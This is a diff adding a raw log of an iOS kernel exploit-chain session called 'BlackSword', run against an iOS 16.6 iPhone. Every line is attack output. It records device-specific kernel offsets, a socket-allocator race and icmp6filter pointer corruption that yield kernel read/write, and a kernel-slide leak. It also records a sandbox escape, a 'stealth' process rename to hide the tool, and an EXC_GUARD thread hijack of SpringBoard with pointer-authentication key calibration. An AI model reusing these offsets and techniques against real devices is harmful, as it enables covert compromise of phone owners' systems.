@@ -1,0 +1,85 @@
+# BlackSword chain session 2026-12-09 22:49:32
+[22:49:32.479] [KRW] not ready: missing sockets control=-1 rw=-1
+[22:49:32.479] [ESP] Step 1: Running kernel exploit...
+[22:49:32.480] [offsets] applied 20G75 T8101 KC-verified profile
+[22:49:32.480] [ENV] iOS 16.6 (build 20G75, xnu 22.6.0) device=iPhone13,2 model=D53gAP
+[22:49:32.480] [ENV] engine: PAC=yes below17=yes A18+=no exploit=DarkSword (data-only, no PPL/PSC)
+[22:49:32.480] [ENV] offset band: iOS 16.0-16.7 + 20G75 T8101 profile
+[22:49:32.480] [ENV] proc: p_ucred=0x0 p_task=0x0 p_fd=0xd0 fd_ofiles=0x28 fd_cdir=0x48 task_map=0x28
+[22:49:32.480] [ENV] thread: t_tro=0x370 tro_proc=0x10 tro_task=0x20 ctid=0x418 kstackptr=0xf0 threads_next=0x360
+[22:49:32.480] [ENV] thread2: upcb=0xb0 ctxdata=0xa8 mutex=0x3a0 ast=0x340 guard=0x318 mach_exc=0x0
+[22:49:32.480] [ENV] label: cr_label=0x78 l_perpolicy_amfi=0x8 kalloc_view=0x10
+[22:49:32.480] [KRW] No cached state — running fresh exploit chain.
+[22:49:32.480] [+] Running on non-A18/M4 device
+[22:49:32.480] [KRW] Racing TCP socket zone allocator...
+[22:49:32.481] [+] readFd: 5
+[22:49:32.481] [+] writeFd: 6
+[22:49:32.481] [i] process marker guest='BlackSword' host='BlackSword' kernel='BlackSword'
+[22:49:32.481] [i] process_marker[0]=BlackSword
+[22:49:32.481] [i] totalSearchMappingPagesNum: 0x10000
+[22:49:32.481] [i] searchMappingSize: 0x8000000
+[22:49:32.481] [i] totalSearchMappingSize: 0x40000000
+[22:49:32.481] [i] searchMappingNum: 0x8
+[22:49:32.484] [+] physicalMappingAddress: 0x11e320000
+[22:49:32.484] [+] pcObject: 41735
+[22:49:32.484] [+] pcAddress: 0xbd745c000
+[22:49:32.490] [KRW] not ready: missing sockets control=-1 rw=-1
+[22:49:32.515] [KRW] not ready: missing sockets control=-1 rw=-1
+[22:49:33.104] [i] socketPortsCount: 22528
+[22:49:33.105] [i] startPcbId: 270372
+[22:49:33.105] [i] endPcbId: 315426
+[22:49:33.105] [i] looking in search mapping: 0
+[22:49:34.810] [+] matched PCB via process marker: BlackSword
+[22:49:34.810] [+] pcbStartOffset: 0
+[22:49:34.810] [+] targetInpGencnt: 0x4567e
+[22:49:34.810] [+] inpListNextPointer: 0xffffffe80447c400
+[22:49:34.810] [+] icmp6Filter: 0xffffffeccc458920
+[22:49:34.810] [KRW] restore snapshot saved controlFilter=0xffffffeccc458920 rwFilter=0xffffffeccc458900
+[22:49:34.810] [+] Corrupting icmp6filter pointer...
+[22:49:34.822] [+] target corrupted: 0xffffffe80447c550
+[22:49:34.822] [+] Found control_socket at idx: 6957
+[22:49:34.903] [+] pe_v1: post-acquire cleanup complete
+[22:49:34.903] [+] highestSuccessIdx: 498
+[22:49:34.903] [+] successReadCount: 174
+[22:49:34.915] [OK] Kernel memory r/w acquired.
+[22:49:34.915] [stealth] p_comm BlackSword -> nsftr (proc=0xffffffe8017d2550 off=0x579)
+[22:49:34.915] [stealth] early p_comm rename at krw-ready (fix24a)
+[22:49:34.915] [+] controlSocketPcb: 0xffffffe80447c000
+[22:49:34.915] [+] proto walk[0]: socket=0xffffffe80444b1a0 proto=0xfffffff01041fcc0
+[22:49:34.915] [+] searching for kernel Mach-O header from 0xfffffff00e08c000...
+[22:49:34.917] [+] candidate Mach-O at 0xfffffff00d04c000: filetype=11 cpuinfo=0xbc0000002 iter=1040
+[22:49:34.917] [+] candidate Mach-O at 0xfffffff00cf90000: filetype=2 cpuinfo=0x2c0000002 iter=1087
+[22:49:34.917] [+] candidate Mach-O at 0xfffffff00cf88000: filetype=12 cpuinfo=0xc00000002 iter=1089
+[22:49:34.917] [+] found MH_FILESET header at 0xfffffff00cf88000
+[22:49:34.917] [+] kernel_base:  0xfffffff00cf88000
+[22:49:34.917] [+] kernel_slide: 0x5f84000
+[22:49:34.917] [OK] Kernel mapped at 0xfffffff00cf88000 (slide +0x5f84000).
+[22:49:34.917] early_kread64(0xfffffff00cf88000) -> 0x100000cfeedfacf
+[22:49:34.917] win??
+[22:49:35.922] [ESP] Kernel r/w established, slide=0x5f84000
+[22:49:36.020] [kc] direct copy succeeded (sandbox-free)
+[22:49:36.078] Starting XPF with /var/mobile/Documents/kc (Darwin Kernel Version 22.6.0: Wed Jun 28 20:50:15 PDT 2023; root:xnu-8796.142.1~1/RELEASE_ARM64_T8101)
+[22:49:36.078] Kernel base: 0xfffffff007004000
+[22:49:36.078] Kernel entry: 0xfffffff007d7c540
+[22:49:36.107] [xpf] allproc offset from base: 0x34ff670
+[22:49:36.116] [xpf] t1sz_boot: 0x19
+[22:49:36.116] XPF finished in 0.038050 seconds
+[22:49:36.116] [ESP] Sandbox already escaped
+[22:49:36.116] [ESP] Step 3: Opening SpringBoard channel...
+[22:49:36.117] [RemoteCall] Found SpringBoard in kernel (pid=422) — preparing EXC_GUARD thread hijack.
+[22:49:36.118] [rc16] helper staged target=0xffffffeab78b8710 dummy mutex fake=0x10000000 original=0
+[22:49:36.326] [rc16] iter 0 stack tro replace count=1 base=0xffffffe4bc2f4000
+[22:49:36.431] [rc16] verify exc-actions after-stack-swap: thread=0xffffffeab78b8710 tro=0xffffffe7b31519c0 actions=0xffffffeab4051a00 port=0xe7c02feb97e098a0 expected=0xffffffeb97e098a0 dummy=0 behavior=0x80000002 flavor=0x6 ok=1
+[22:49:36.431] [rc16] helper cleanup kstack=0 success=1
+[22:49:36.431] [rc16] helper staged target=0xffffffeab76bd480 dummy mutex fake=0x10000000 original=0
+[22:49:36.640] [rc16] iter 0 stack tro replace count=1 base=0xffffffe4bc7bc000
+[22:49:36.745] [rc16] verify exc-actions after-stack-swap: thread=0xffffffeab76bd480 tro=0xffffffe7b31467a0 actions=0xffffffeab4051000 port=0xed7886b97e098a0 expected=0xffffffeb97e098a0 dummy=0 behavior=0x80000002 flavor=0x6 ok=1
+[22:49:36.745] [rc16] helper cleanup kstack=0 success=1
+[22:49:36.745] [RemoteCall] EXC_GUARD injected on 2 thread(s) — waiting for trap.
+[22:49:36.745] [RemoteCall] Thread trapped — hijacking execution inside SpringBoard.
+[22:49:38.258] [pac] gadget=0x190b5ef8c keyA=0xf420d79db453e1dd keyB=0xfeedfacefeedfad5 addr=0x1f9c5aca4 mod=0x7481000000000000
+[22:49:38.258] [pac] exc=0x1 code=[0x101 0x401] x16=0x1f9c5aca4 pc=0x401 lr=0x401
+[22:49:38.258] [pac] gadget=0x190b5ef8c keyA=0xf420d79db453e1dd keyB=0xfeedfacefeedfad5 addr=0x1f9c5aca4 mod=0x748100004b000000
+[22:49:38.258] [pac] exc=0x1 code=[0x101 0x401] x16=0x1f9c5aca4 pc=0x401 lr=0x401
+[22:49:38.259] [rc16] PAC calibrate thread=0xffffffeab78b8710 pc=0x1f9c5aca4 kernel=0x15021281f9c5aca4 plain=0x1f9c5aca4 blend=0x1f9c5aca4 inlPlain=0x1f9c5aca4 inlBlend=0x1f9c5aca4 match=0 flags=0x4b00000c
+[22:49:38.259] [rc16] PAC key mismatch — resuming original state, not touching the thread (no crash)
